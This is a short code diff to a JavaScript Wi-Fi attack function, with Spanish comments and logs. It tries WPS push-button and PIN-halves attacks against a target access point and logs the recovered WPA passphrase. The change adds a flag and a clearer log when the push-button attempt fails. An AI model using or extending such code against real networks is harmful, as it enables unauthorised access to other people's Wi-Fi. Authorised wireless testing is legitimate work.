@@ -4985,9 +4985,11 @@ window.simpleAttack = async function () {
           log(`[WPS] Objetivo con WPS activo (config_methods=${n.wps_config_methods ?? '?'}, state=${n.wps_state ?? '?'}${wpsMethodsKnown ? '' : ', métodos no medidos'}) → lanzando bucle PIN nativo AIC (mitades, P1/P2=0)…`, 'warn');
         }
         let wpsRes = null;
+        let pbcTried = false;
         try {
           // 1) PBC primero (o único PBC): barato y captura la ventana del botón.
           if ((pbcOnly || (pbcFirst && canPbc)) && !window._simpleStop) {
+            pbcTried = true;
             const pr = await window.__invoke('aic_wps_probe', { bssid, freq: freqMhz, ssid, pin: 'pbc' });
             const pbcWon = !!(pr && (pr.success || pr.pin_first_half_ok || (pr.credential && pr.credential.psk)));
             if (pbcWon || pbcOnly) wpsRes = pr;
@@ -5000,7 +5002,9 @@ window.simpleAttack = async function () {
           }
           const r = wpsRes;
           if (!r) {
-            log('[WPS] Sin métodos WPS utilizables (ni PIN ni PBC): no se lanza el ataque WPS.', 'info');
+            log(pbcTried
+              ? '[WPS] PBC intentado sin éxito y el AP no anuncia métodos PIN: no hay más que probar por WPS.'
+              : '[WPS] Sin métodos WPS utilizables (ni PIN ni PBC): no se lanza el ataque WPS.', 'info');
           } else if (r && r.success && r.credential && r.credential.psk) {
             const pin = r.pin ? ` PIN ${r.pin}` : '';
             log(`✅ WPS NATIVO: PSK recuperada de M8${pin}: ${r.credential.psk}`, 'ok');
